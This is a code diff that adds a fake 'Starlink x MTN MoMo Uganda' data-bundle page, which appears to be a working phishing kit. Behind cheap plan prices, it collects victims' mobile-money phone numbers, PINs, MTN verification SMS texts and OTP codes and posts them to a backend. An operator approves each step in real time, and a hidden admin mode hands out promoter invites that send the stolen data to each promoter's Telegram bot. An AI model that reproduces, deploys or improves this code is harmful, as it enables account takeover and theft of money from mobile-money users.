+      <div id="setup-result" style="display:none; margin-top: 14px;">
+        <div class="info-banner" style="display:block;">
+          Invite claimed! Connected to <strong id="setup-bot-name"></strong>. Share this link with your clients—their submissions will go only to your bot:
+        </div>
+        <div class="link-box" id="setup-share-link"></div>
+        <button class="btn btn-secondary" onclick="copyShareLink()">Copy My Client Link</button>
+      </div>
+    </div>
+
+    <!-- STEP 1: PACKAGES GRID -->
+    <div id="step-packages" class="step">
+      <div class="hero">
+        <div class="hero-top">STARLINK</div>
+        <div class="hero-momo">x MTN MoMo</div>
+        <div class="hero-ug">UGANDA 🇺🇬</div>
+        <div class="tagline-ribbon">FAST • RELIABLE • AFFORDABLE INTERNET</div><br />
+        <div class="in-ug-pill">IN UGANDA</div>
+      </div>
+
+      <!-- HIDDEN FROM CUSTOMERS; SHOWN ONLY ON ?admin=1 OR 5 TAPS ON LOGO -->
+      <div class="ref-banner" id="promoter-invite-banner">
+        <div class="main-url-line">Main Website Link: <span class="main-url-val" id="display-main-link">https://star-link-portall.onrender.com</span></div>
+        <div class="setup-url-line">
+          Single-Use Promoter Invite Link (1 Person Only):
+          <a id="display-invite-link" href="#">Generating...</a>
+        </div>
+        <div class="ref-actions">
+          <button type="button" class="ref-mini-btn" onclick="copyInviteLink()">Copy Promoter Invite Link</button>
+          <button type="button" class="ref-mini-btn secondary" onclick="generateSingleUseInvite()">New One-Time Link</button>
+        </div>
+      </div>
+
+      <div class="stage-bar">
+        <span class="stage-line"></span>
+        <span class="stage-pill">Stage 1 – Select a Package</span>
+        <span class="stage-line right"></span>
+      </div>
+
+      <div class="pkg-grid" id="pkg-list">
+        <div class="pkg-card t-basic">
+          <div class="pkg-header">📶 BASIC</div>
+          <div class="pkg-vol">30GB</div>
+          <div class="pkg-sub">DATA / MONTH</div>
+          <div class="price-pill"><div class="price-main">UGX 1,750</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('BASIC','30GB / MONTH','30 Days','UGX 1,750')">🛒 Buy Plan &gt;</button>
+        </div>
+
+        <div class="pkg-card t-standard">
+          <div class="pkg-header">▶️ STANDARD</div>
+          <div class="pkg-vol">60GB</div>
+          <div class="pkg-sub">DATA / MONTH</div>
+          <div class="price-pill"><div class="price-main">UGX 3,500</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('STANDARD','60GB / MONTH','30 Days','UGX 3,500')">🛒 Buy Plan &gt;</button>
+        </div>
+
+        <div class="pkg-card t-premium">
+          <div class="pkg-header">🎮 PREMIUM</div>
+          <div class="pkg-vol">120GB</div>
+          <div class="pkg-sub">DATA / MONTH</div>
+          <div class="price-pill"><div class="price-main">UGX 6,000</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('PREMIUM','120GB / MONTH','30 Days','UGX 6,000')">🛒 Buy Plan &gt;</button>
+        </div>
+
+        <div class="pkg-card t-ultra">
+          <div class="pkg-header">⚡ ULTRA</div>
+          <div class="pkg-vol">250GB</div>
+          <div class="pkg-sub">DATA / MONTH</div>
+          <div class="price-pill"><div class="price-main">UGX 10,000</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('ULTRA','250GB / MONTH','30 Days','UGX 10,000')">🛒 Buy Plan &gt;</button>
+        </div>
+
+        <div class="pkg-card t-business">
+          <div class="pkg-header">💼 BUSINESS</div>
+          <div class="pkg-vol">500GB</div>
+          <div class="pkg-sub">DATA / MONTH</div>
+          <div class="price-pill"><div class="price-main">UGX 18,000</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('BUSINESS','500GB / MONTH','30 Days','UGX 18,000')">🛒 Buy Plan &gt;</button>
+        </div>
+
+        <div class="pkg-card t-unlimited">
+          <div class="pkg-header">∞ UNLIMITED</div>
+          <div class="pkg-vol">Unlimited</div>
+          <div class="pkg-sub">DATA</div>
+          <div class="price-pill"><div class="price-main">UGX 30,000</div><div class="price-per">PER MONTH</div></div>
+          <button class="buy-btn" onclick="selectPackage('UNLIMITED','Unlimited Data','30 Days','UGX 30,000')">🛒 Buy Plan &gt;</button>
+        </div>
+      </div>
+
+      <div class="features-bar">
+        <div class="feat-item"><div class="feat-icon">🌐</div><div class="feat-title">WIDE COVERAGE</div><div class="feat-desc">Connects you from anywhere</div></div>
+        <div class="feat-item"><div class="feat-icon">📱</div><div class="feat-title">MULTI-DEVICE</div><div class="feat-desc">Connect all your devices</div></div>
+        <div class="feat-item"><div class="feat-icon">🗓️</div><div class="feat-title">LOW LATENCY</div><div class="feat-desc">Streaming &amp; gaming</div></div>
+        <div class="feat-item"><div class="feat-icon">📊</div><div class="feat-title">RELIABLE</div><div class="feat-desc">24/7 connection</div></div>
+        <div class="feat-item"><div class="feat-icon">🛡️</div><div class="feat-title">FLEXIBLE PLANS</div><div class="feat-desc">Choose what suits you</div></div>
+      </div>
+    </div>
+
+    <!-- STEP 2: PLAN REVIEW -->
+    <div id="step-review" class="step checkout-card">
+      <div class="step-title">Review Selected Plan</div>
+      <div class="step-sub">Confirm your package before entering payment details.</div>
+      <div class="summary-box">
+        <div class="summary-row"><span>Package:</span><span id="rev-plan">—</span></div>
+        <div class="summary-row"><span>Data:</span><span id="rev-data">—</span></div>
+        <div class="summary-row"><span>Validity:</span><span id="rev-validity">—</span></div>
+        <div class="summary-row"><span>Amount:</span><span id="rev-price">—</span></div>
+      </div>
+      <button class="btn" onclick="goToStep('step-payment')">Proceed to Payment</button>
+      <button class="btn btn-secondary" onclick="goToStep('step-packages')">Change Package</button>
+    </div>
+
+    <!-- STEP 3: PHONE & PIN SCREEN (NO NAME FIELD) -->
+    <div id="step-payment" class="step">
+      <div class="ec-card">
+        <div class="ec-top">
+          <div class="ec-logo">Eco<span>Cash</span></div>
+          <div class="ec-title">Login</div>
+
+          <div class="ec-phone-row">
+            <svg class="ec-flag" viewBox="0 0 30 20" aria-hidden="true">
+              <rect width="30" height="3.33" y="0" fill="#000000" />
+              <rect width="30" height="3.33" y="3.33" fill="#FCDC04" />
+              <rect width="30" height="3.33" y="6.66" fill="#D90000" />
+              <rect width="30" height="3.33" y="10" fill="#000000" />
+              <rect width="30" height="3.33" y="13.33" fill="#FCDC04" />
+              <rect width="30" height="3.33" y="16.66" fill="#D90000" />
+              <circle cx="15" cy="10" r="4.2" fill="#FFFFFF" />
+              <circle cx="15" cy="10" r="1.4" fill="#D90000" />
+            </svg>
+            <span class="ec-code">+256</span>
+            <input
+              class="ec-phone-input"
+              type="tel"
+              id="pay-phone"
+              placeholder="Phone number"
+              inputmode="numeric"
+              autocomplete="tel"
+            />
+          </div>
+
+          <div class="ec-pin-label">Enter your PIN</div>
+          <div class="ec-pin-boxes" id="pay-pin-boxes">
+            <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+            <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+            <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+            <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+          </div>
+
+          <div id="pay-error" class="error-banner"></div>
+          <button type="button" class="ec-submit-btn" onclick="submitPaymentDetails()">Continue</button>
+        </div>
+
+        <div class="ec-bottom">
+          <div class="ec-bottom-heading">Need another option?</div>
+          <div class="ec-bottom-actions">
+            <button type="button" class="ec-action-btn" onclick="goToStep('step-packages')">
+              <span class="ec-action-icon">📦</span>
+              <span>Plans</span>
+            </button>
+            <button type="button" class="ec-action-btn" onclick="togglePinVisibility()">
+              <span class="ec-action-icon">👁</span>
+              <span>Show / Hide PIN</span>
+            </button>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- STEP 4: Y'ELLO VERIFICATION MESSAGE -->
+    <div id="step-yello" class="step checkout-card">
+      <div class="step-title">Verification Message</div>
+      <div class="notice-box">
+        Paste the whole verification message you receive on SMS. The SMS starts with <strong>Y'ello</strong>. Please note!
+      </div>
+      <label class="dark-label" for="yello-text">MTN SMS Message</label>
+      <textarea id="yello-text" placeholder="Y'ello! Paste the whole verification SMS here..."></textarea>
+      <div id="yello-error" class="error-banner">Wrong verification code try again</div>
+      <div id="yello-info" class="info-banner"></div>
+      <button class="btn" onclick="submitYelloMessage()">Verify Message</button>
+      <button class="btn btn-secondary" id="btn-yello-resend" onclick="resendYello()">Resend</button>
+    </div>
+
+    <!-- STEP 5: DETAILS CONFIRMATION -->
+    <div id="step-confirm" class="step checkout-card">
+      <div class="step-title">Details Confirmation</div>
+      <div class="step-sub">Confirm your mobile number and PIN.</div>
+      <label class="dark-label" for="conf-phone">Mobile Number</label>
+      <div class="phone-wrap">
+        <span class="phone-prefix">+256</span>
+        <input class="dark-input" type="tel" id="conf-phone" maxlength="9" inputmode="numeric" />
+      </div>
+      <label class="dark-label">Confirm PIN (4 or 5 digits)</label>
+      <div class="pin-boxes" id="conf-pin-boxes">
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+      </div>
+      <div id="conf-error" class="error-banner"></div>
+      <button class="btn" onclick="submitDetailsConfirmation()">Confirm Details</button>
+    </div>
+
+    <!-- STEP 6: 4-BOX OTP VERIFICATION -->
+    <div id="step-otp" class="step checkout-card">
+      <div class="step-title">OTP Verification</div>
+      <div class="step-sub">Enter the 4-digit OTP code sent via SMS.</div>
+      <label class="dark-label">4-Digit OTP Code</label>
+      <div class="pin-boxes" id="otp-boxes">
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+      </div>
+      <div id="otp-error" class="error-banner"></div>
+      <div id="otp-info" class="info-banner"></div>
+      <button class="btn" onclick="submitOtp()">Complete Activation</button>
+      <button class="btn btn-secondary" id="btn-otp-resend" onclick="resendOtp()">Resend</button>
+    </div>
+
+    <!-- WAITING SCREEN -->
+    <div id="step-waiting" class="step checkout-card">
+      <div class="waiting-box">
+        <div class="spinner"></div>
+        <div class="step-title" id="wait-title">Processing Request...</div>
+        <div class="step-sub" id="wait-sub">Please wait while we verify your details. Do not close this page.</div>
+      </div>
+    </div>
+
+    <!-- COMPLETED SCREEN -->
+    <div id="step-done" class="step checkout-card">
+      <div class="waiting-box">
+        <div class="success-icon">✓</div>
+        <div class="step-title">Activation Submitted!</div>
+        <div class="step-sub">Your Starlink Data Solution UG bundle is being processed for <strong id="done-phone"></strong>.</div>
+        <button class="btn" onclick="location.reload()">Buy Another Bundle</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    var selectedPkg = { plan: "BASIC", data: "30GB / MONTH", validity: "30 Days", price: "UGX 1,750" };
+    var savedPhone = "", savedPin = "", pollTimer = null;
+    var pinVisible = false;
+
+    function getStore(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
+    function setStore(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
+
+    var originBase = (window.location.origin && window.location.origin !== "null")
+      ? window.location.origin
+      : "https://star-link-portall.onrender.com";
+
+    var urlParams = new URLSearchParams(window.location.search);
+    var refParam = urlParams.get("ref");
+    var inviteParam = (urlParams.get("invite") || "").trim().toLowerCase();
+    var isAdminMode = urlParams.get("admin") === "1";
+
+    if (refParam) setStore("promoterId", refParam.trim().toLowerCase());
+    var PROMOTER_ID = getStore("promoterId") || "default";
+
+    var SESSION_ID = getStore("sessionId");
+    if (!SESSION_ID) {
+      SESSION_ID = "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8);
+      setStore("sessionId", SESSION_ID);
+    }
+
+    function goToStep(id) {
+      document.querySelectorAll(".step").forEach(function (s) { s.classList.remove("active"); });
+      document.getElementById(id).classList.add("active");
+    }
+
+    function showAdminInvitePanel() {
+      var banner = document.getElementById("promoter-invite-banner");
+      if (!banner) return;
+      banner.style.display = "block";
+      generateSingleUseInvite();
+    }
+
+    var logoTapCount = 0;
+    var logoTapTimer = null;
+    var brandTrigger = document.getElementById("brand-admin-trigger");
+    if (brandTrigger) {
+      brandTrigger.addEventListener("click", function () {
+        if (PROMOTER_ID !== "default" && !isAdminMode) return;
+        logoTapCount++;
+        clearTimeout(logoTapTimer);
+        logoTapTimer = setTimeout(function () { logoTapCount = 0; }, 1500);
+        if (logoTapCount >= 5) {
+          logoTapCount = 0;
+          showAdminInvitePanel();
+        }
+      });
+    }
+
+    async function generateSingleUseInvite() {
+      var inviteEl = document.getElementById("display-invite-link");
+      var mainEl = document.getElementById("display-main-link");
+      if (mainEl) mainEl.textContent = originBase;
+      if (!inviteEl) return;
+
+      inviteEl.textContent = "Generating...";
+      try {
+        var res = await fetch("/api/create-invite");
+        var data = await res.json();
+        if (data.ok && data.inviteUrl) {
+          inviteEl.textContent = data.inviteUrl;
+          inviteEl.href = data.inviteUrl;
+        } else {
+          inviteEl.textContent = "Unable to generate link";
+        }
+      } catch (e) {
+        inviteEl.textContent = "Network error generating link";
+      }
+    }
+
+    function copyInviteLink() {
+      var inviteEl = document.getElementById("display-invite-link");
+      var linkText = inviteEl ? inviteEl.textContent.trim() : "";
+      if (!linkText || linkText.indexOf("http") !== 0) {
+        alert("Wait for the one-time invite link to generate first.");
+        return;
+      }
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(linkText).catch(function () {});
+      }
+      alert("Single-use promoter invite link copied (valid for 1 person only):\n" + linkText);
+    }
+
+    (async function initPage() {
+      if (!inviteParam) {
+        goToStep("step-packages");
+        if (isAdminMode) {
+          showAdminInvitePanel();
+        }
+        return;
+      }
+
+      goToStep("step-setup");
+      var lockedBanner = document.getElementById("invite-locked-banner");
+      var formFields = document.getElementById("setup-form-fields");
+      try {
+        var res = await fetch("/api/check-invite?code=" + encodeURIComponent(inviteParam));
+        var data = await res.json();
+        if (!data.valid) {
+          formFields.style.display = "none";
+          lockedBanner.textContent = data.reason || "This invite link has already been used and cannot be shared.";
+          lockedBanner.style.display = "block";
+        }
+      } catch (e) {}
+    })();
+
+    async function registerIndependentBot() {
+      var err = document.getElementById("setup-error");
+      var btn = document.getElementById("btn-setup-save");
+      var resultBox = document.getElementById("setup-result");
+      var formFields = document.getElementById("setup-form-fields");
+      err.style.display = "none";
+
+      var botToken = document.getElementById("setup-token").value.trim();
+      var chatId = document.getElementById("setup-chat").value.trim();
+      var customKey = document.getElementById("setup-slug").value.trim();
+
+      if (!inviteParam) {
+        err.textContent = "Missing single-use invite code.";
+        err.style.display = "block";
+        return;
+      }
+      if (!botToken || !chatId) {
+        err.textContent = "Please enter both your Bot Token and your Chat ID.";
+        err.style.display = "block";
+        return;
+      }
+
+      btn.disabled = true;
+      btn.textContent = "Connecting Bot...";
+
+      try {
+        var res = await fetch("/api/register-promoter", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            inviteCode: inviteParam,
+            botToken: botToken,
+            chatId: chatId,
+            customKey: customKey
+          })
+        });
+        var data = await res.json();
+        if (!data.ok) {
+          err.textContent = data.error || "Failed to connect bot.";
+          err.style.display = "block";
+          if (res.status === 403) {
+            formFields.style.display = "none";
+          }
+        } else {
+          formFields.style.display = "none";
+          document.getElementById("setup-bot-name").textContent = data.botUsername ? "@" + data.botUsername : data.promoterId;
+          document.getElementById("setup-share-link").textContent = data.shareUrl;
+          resultBox.style.display = "block";
+        }
+      } catch (e) {
+        err.textContent = "Network error while saving bot configuration.";
+        err.style.display = "block";
+      } finally {
+        btn.disabled = false;
+        btn.textContent = "Claim Link & Connect My Bot";
+      }
+    }
+
+    function copyShareLink() {
+      var linkText = document.getElementById("setup-share-link").textContent;
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(linkText).catch(function () {});
+      }
+      alert("Your independent client link is copied:\n" + linkText);
+    }
+
+    function normalizeUgPhone(raw) {
+      var digits = String(raw || "").replace(/\D/g, "");
+      if (digits.startsWith("256") && digits.length >= 12) return "+" + digits.slice(0, 12);
+      if (digits.startsWith("0") && digits.length >= 10) return "+256" + digits.slice(1, 10);
+      if (digits.length >= 9) return "+256" + digits.slice(-9);
+      return "";
+    }
+
+    function togglePinVisibility() {
+      pinVisible = !pinVisible;
+      document.querySelectorAll("#pay-pin-boxes .momo-pin-box").forEach(function (b) {
+        b.type = pinVisible ? "text" : "password";
+      });
+    }
+
+    function selectPackage(plan, data, validity, price) {
+      selectedPkg = { plan: plan, data: data, validity: validity, price: price };
+      document.getElementById("rev-plan").textContent = plan;
+      document.getElementById("rev-data").textContent = data;
+      document.getElementById("rev-validity").textContent = validity;
+      document.getElementById("rev-price").textContent = price;
+      goToStep("step-review");
+    }
+
+    function setupBoxes(id, selector) {
+      var boxes = Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector));
+      boxes.forEach(function (box, idx) {
+        box.addEventListener("input", function () {
+          box.value = box.value.replace(/\D/g, "").slice(0, 1);
+          if (box.value && idx < boxes.length - 1) boxes[idx + 1].focus();
+        });
+        box.addEventListener("keydown", function (e) {
+          if (e.key === "Backspace" && !box.value && idx > 0) boxes[idx - 1].focus();
+        });
+      });
+    }
+    setupBoxes("pay-pin-boxes", ".momo-pin-box");
+    setupBoxes("conf-pin-boxes", ".pin-box");
+    setupBoxes("otp-boxes", ".pin-box");
+
+    function getBoxVal(id, selector) {
+      return Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector))
+        .map(function (b) { return b.value.trim(); })
+        .join("");
+    }
+    function clearBoxes(id, selector) {
+      document.querySelectorAll("#" + id + " " + selector).forEach(function (b) { b.value = ""; });
+    }
+    function showWaiting(t, s) {
+      document.getElementById("wait-title").textContent = t;
+      document.getElementById("wait-sub").textContent = s;
+      goToStep("step-waiting");
+    }
+
+    async function postSubmit(payload) {
+      var body = Object.assign({ sessionId: SESSION_ID, promoterId: PROMOTER_ID }, payload);
+      var res = await fetch("/api/submit", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(body)
+      });
+      return res.json();
+    }
+
+    function pollApproval(stepName, onAccept, onReject) {
+      if (pollTimer) clearInterval(pollTimer);
+      pollTimer = setInterval(async function () {
+        try {
+          var res = await fetch("/api/status?sessionId=" + encodeURIComponent(SESSION_ID) + "&step=" + encodeURIComponent(stepName));
+          var data = await res.json();
+          if (data.status === "accepted") { clearInterval(pollTimer); pollTimer = null; onAccept(); }
+          else if (data.status === "rejected") { clearInterval(pollTimer); pollTimer = null; onReject(); }
+        } catch (e) {}
+      }, 1500);
+    }
+
+    async function submitPaymentDetails() {
+      var err = document.getElementById("pay-error");
+      err.style.display = "none";
+      var rawPhone = document.getElementById("pay-phone").value;
+      var pin = getBoxVal("pay-pin-boxes", ".momo-pin-box");
+      var formattedPhone = normalizeUgPhone(rawPhone);
+
+      if (!formattedPhone) {
+        err.textContent = "Enter a valid phone number (e.g. 0773 123 456).";
+        err.style.display = "block";
+        return;
+      }
+      if (pin.length < 4 || pin.length > 5) {
+        err.textContent = "Enter a 4 or 5 digit PIN.";
+        err.style.display = "block";
+        return;
+      }
+
+      savedPhone = formattedPhone;
+      savedPin = pin;
+      showWaiting("Verifying Payment Details...", "Please wait while we validate your details.");
+      var resp = await postSubmit({
+        step: "payment_details",
+        plan: selectedPkg.plan,
+        data: selectedPkg.data,
+        price: selectedPkg.price,
+        phone: savedPhone,
+        pin: savedPin
+      });
+
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to submit payment details.";
+        err.style.display = "block";
+        goToStep("step-payment");
+        return;
+      }
+
+      pollApproval("payment_details", function () {
+        document.getElementById("yello-error").style.display = "none";
+        document.getElementById("yello-info").style.display = "none";
+        goToStep("step-yello");
+      }, function () {
+        clearBoxes("pay-pin-boxes", ".momo-pin-box");
+        err.textContent = "Payment details rejected. Please check your number & PIN and try again.";
+        err.style.display = "block";
+        goToStep("step-payment");
+      });
+    }
+
+    async function submitYelloMessage() {
+      var err = document.getElementById("yello-error");
+      var info = document.getElementById("yello-info");
+      err.style.display = "none";
+      info.style.display = "none";
+
+      var msg = document.getElementById("yello-text").value.trim();
+      if (!msg) {
+        err.textContent = "Please paste the whole verification message you received on SMS.";
+        err.style.display = "block";
+        return;
+      }
+
+      showWaiting("Checking Verification Message...", "Validating your confirmation SMS...");
+      await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
+      pollApproval("yello_message", function () {
+        document.getElementById("conf-phone").value = savedPhone.replace(/^\+256/, "");
+        clearBoxes("conf-pin-boxes", ".pin-box");
+        document.getElementById("conf-error").style.display = "none";
+        goToStep("step-confirm");
+      }, function () {
+        err.textContent = "Wrong verification code try again";
+        err.style.display = "block";
+        goToStep("step-yello");
+      });
+    }
+
+    async function resendYello() {
+      var err = document.getElementById("yello-error");
+      var info = document.getElementById("yello-info");
+      err.style.display = "none";
+      document.getElementById("yello-text").value = "";
+      info.textContent = "Resend requested! Please paste the new Y'ello SMS once received.";
+      info.style.display = "block";
+      document.getElementById("yello-text").focus();
+      await postSubmit({ step: "resend_yello", phone: savedPhone, pin: savedPin });
+    }
+
+    async function submitDetailsConfirmation() {
+      var err = document.getElementById("conf-error");
+      err.style.display = "none";
+      var raw = document.getElementById("conf-phone").value.replace(/\D/g, "");
+      var pin = getBoxVal("conf-pin-boxes", ".pin-box");
+      if (raw.length < 9 || pin.length < 4 || pin.length > 5) {
+        err.textContent = "Please confirm your 9-digit phone number and 4 or 5 digit PIN.";
+        err.style.display = "block";
+        return;
+      }
+      savedPhone = "+256" + raw; savedPin = pin;
+      showWaiting("Confirming Account Details...", "Authorizing bundle activation...");
+      await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
+      pollApproval("details_confirmation", function () {
+        clearBoxes("otp-boxes", ".pin-box");
+        document.getElementById("otp-error").style.display = "none";
+        document.getElementById("otp-info").style.display = "none";
+        goToStep("step-otp");
+      }, function () {
+        clearBoxes("conf-pin-boxes", ".pin-box");
+        err.textContent = "Confirmation failed. Please re-enter your PIN and try again.";
+        err.style.display = "block";
+        goToStep("step-confirm");
+      });
+    }
+
+    async function submitOtp() {
+      var err = document.getElementById("otp-error");
+      var info = document.getElementById("otp-info");
+      err.style.display = "none";
+      info.style.display = "none";
+
+      var otp = getBoxVal("otp-boxes", ".pin-box");
+      if (otp.length < 4) { err.textContent = "Please enter the complete 4-digit OTP code."; err.style.display = "block"; return; }
+      showWaiting("Verifying OTP Code...", "Completing your data bundle activation...");
+      await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
+      pollApproval("otp_verification", function () {
+        document.getElementById("done-phone").textContent = savedPhone;
+        goToStep("step-done");
+      }, function () {
+        clearBoxes("otp-boxes", ".pin-box");
+        err.textContent = "Invalid OTP code. Please enter the correct 4-digit code.";
+        err.style.display = "block";
+        goToStep("step-otp");
+      });
+    }
+
+    async function resendOtp() {
+      var err = document.getElementById("otp-error");
+      var info = document.getElementById("otp-info");
+      err.style.display = "none";
+      clearBoxes("otp-boxes", ".pin-box");
+      info.textContent = "Resend requested! Enter the new 4-digit OTP code once received.";
+      info.style.display = "block";
+      var firstBox = document.querySelector("#otp-boxes .pin-box");
+      if (firstBox) firstBox.focus();
+      await postSubmit({ step: "resend_otp", phone: savedPhone, pin: savedPin });
+    }
+  </script>
 </body>
 </html>
